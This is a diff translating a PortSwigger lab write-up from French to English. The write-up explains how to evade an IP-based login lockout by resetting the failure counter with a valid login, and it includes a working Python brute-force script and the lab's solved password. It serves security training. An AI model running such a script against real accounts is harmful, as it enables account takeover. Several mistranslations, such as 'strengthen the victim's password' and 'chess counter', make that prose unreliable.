@@ -1,43 +1,62 @@
 ---
+description: >-
+  Broken Brute-Force Protection with IP-Based Blocking notes for PortSwigger Web Security Academy labs, including exploitation workflow, payload testing, Burp Suite validation, and remediation context.
 icon: key
+layout:
+  width: default
+  title:
+    visible: true
+  description:
+    visible: false
+  tableOfContents:
+    visible: true
+  outline:
+    visible: true
+  pagination:
+    visible: false
+  metadata:
+    visible: true
+  tags:
+    visible: true
+  actions:
+    visible: true
 ---
+# Broken Brute-Force Protection with IP-Based Blocking
 
-# Protection brisée : blocage basé sur l’adresse IP
+### Broken Brute-force Protection, IP Block
 
-### Broken brute-force protection, IP block
+This lab has a logical flaw in its protection against brute force attacks. \
+The goal is to **strengthen the victim's password** and then log in to his account.
 
-Ce laboratoire présente une faille logique dans son mécanisme de protection contre les attaques par force brute.\
-L’objectif est de **forcer le mot de passe de la victime**, puis de se connecter à son compte.
-
-* **Identifiants fournis :** wiener / peter
-* **Nom d’utilisateur de la victime :** carlos
+* **Provided credentials:** wiener / peter
+* **User name of victim:** carlos
 
 {% embed url="https://portswigger.net/web-security/authentication/auth-lab-passwords" %}
 
-#### Observation du mécanisme de blocage
+#### Observation of the Blocking Mechanism
 
-En testant plusieurs combinaisons pour l’utilisateur _carlos_, on constate qu’au bout de **trois tentatives incorrectes**, l’application affiche :
+Testing several combinations for the  carlos  user shows that, after **three incorrect attempts**, the application displays:
 
 > _You have made too many incorrect login attempts. Please try again in 1 minute(s)._
 
-Le site applique donc un **blocage basé sur l’adresse IP** après plusieurs échecs consécutifs.
+The site therefore applies a **block based on IP address** after several consecutive failures.
 
 <figure><img src="../../.gitbook/assets/{CFB5F2FB-FF81-4BA4-BA1D-90CA69F6B159}.png" alt=""><figcaption></figcaption></figure>
 
-### Contournement du blocage IP
+### Contouring IP Blocking
 
-Pour contourner cette protection, on exploite une faille logique :
+To circumvent this protection, a logical flaw is exploited:
 
-* On envoie **deux** tentatives invalides pour _carlos_.
+* We send **two** invalid attempts for  carlos.
 
 <figure><img src="../../.gitbook/assets/{61BF2B62-B49C-48C4-8F6C-B90DECD7A7E0}.png" alt=""><figcaption></figcaption></figure>
 
-* À la **troisième** tentative, on envoie une authentification **valide**, mais avec les identifiants _wiener : peter_.
-* Comme cette connexion réussit, le système **réinitialise le compteur d’échecs** pour cette adresse IP.
+* At the **third** attempt, we send a valid** authentication, but with  wiener IDs: peter.
+* As this connection succeeds, the system ** resets the chess counter** for this IP address.
 
-### Script Python utilisé
+### Python Script Used
 
-Le script suivant automatise l’attaque en testant deux mots de passe pour _carlos_, puis en réinitialisant le compteur via une connexion réussie en tant que _wiener_ :
+The following script automates the attack by testing two passwords for  carlos  and then reset the counter via a successful connection as  wiener:
 
 ```python
 import requests
@@ -47,20 +66,20 @@ url = "https://0a19006903c3409a83f97eef000a00be.web-security-academy.net/login"
 session_cookie = "7iUGnIrXGPogHTIfzuPfAC89Jel0jghh"
 
 passwords = [
-    "123456", "password", "12345678", "qwerty", "123456789", "12345", "1234", 
-    "111111", "1234567", "dragon", "123123", "baseball", "abc123", "football", 
-    "monkey", "letmein", "shadow", "master", "666666", "qwertyuiop", "123321", 
-    "mustang", "1234567890", "michael", "654321", "superman", "1qaz2wsx", 
-    "7777777", "121212", "000000", "qazwsx", "123qwe", "killer", "trustno1", 
-    "jordan", "jennifer", "zxcvbnm", "asdfgh", "hunter", "buster", "soccer", 
-    "harley", "batman", "andrew", "tigger", "sunshine", "iloveyou", "2000", 
-    "charlie", "robert", "thomas", "hockey", "ranger", "daniel", "starwars", 
-    "klaster", "112233", "george", "computer", "michelle", "jessica", "pepper", 
-    "1111", "zxcvbn", "555555", "11111111", "131313", "freedom", "777777", 
-    "pass", "maggie", "159753", "aaaaaa", "ginger", "princess", "joshua", 
-    "cheese", "amanda", "summer", "love", "ashley", "nicole", "chelsea", 
-    "biteme", "matthew", "access", "yankees", "987654321", "dallas", "austin", 
-    "thunder", "taylor", "matrix", "mobilemail", "mom", "monitor", "monitoring", 
+    "123456", "password", "12345678", "qwerty", "123456789", "12345", "1234",
+    "111111", "1234567", "dragon", "123123", "baseball", "abc123", "football",
+    "monkey", "letmein", "shadow", "master", "666666", "qwertyuiop", "123321",
+    "mustang", "1234567890", "michael", "654321", "superman", "1qaz2wsx",
+    "7777777", "121212", "000000", "qazwsx", "123qwe", "killer", "trustno1",
+    "jordan", "jennifer", "zxcvbnm", "asdfgh", "hunter", "buster", "soccer",
+    "harley", "batman", "andrew", "tigger", "sunshine", "iloveyou", "2000",
+    "charlie", "robert", "thomas", "hockey", "ranger", "daniel", "starwars",
+    "klaster", "112233", "george", "computer", "michelle", "jessica", "pepper",
+    "1111", "zxcvbn", "555555", "11111111", "131313", "freedom", "777777",
+    "pass", "maggie", "159753", "aaaaaa", "ginger", "princess", "joshua",
+    "cheese", "amanda", "summer", "love", "ashley", "nicole", "chelsea",
+    "biteme", "matthew", "access", "yankees", "987654321", "dallas", "austin",
+    "thunder", "taylor", "matrix", "mobilemail", "mom", "monitor", "monitoring",
     "montana", "moon", "moscow"
 ]
 
@@ -73,15 +92,15 @@ def login(username, password):
 
 for i in range(0, len(passwords), 2):
     batch = passwords[i:i+2]
-    
+
     for password in batch:
         print(f"Trying carlos:{password}")
         response = login("carlos", password)
-        
+
         if response.status_code == 302:
             print(f"PASSWORD FOUND! carlos:{password}")
             exit()
-    
+
     if i + 2 < len(passwords):
         print("Resetting with wiener:peter")
         login("wiener", "peter")
@@ -90,7 +109,7 @@ for i in range(0, len(passwords), 2):
 print("Password not found")
 ```
 
-Le mot de passe correct pour _carlos_ découvert via l’attaque est :
+The correct password for  carlos  discovered via attack is:
 
 > **michelle**
 
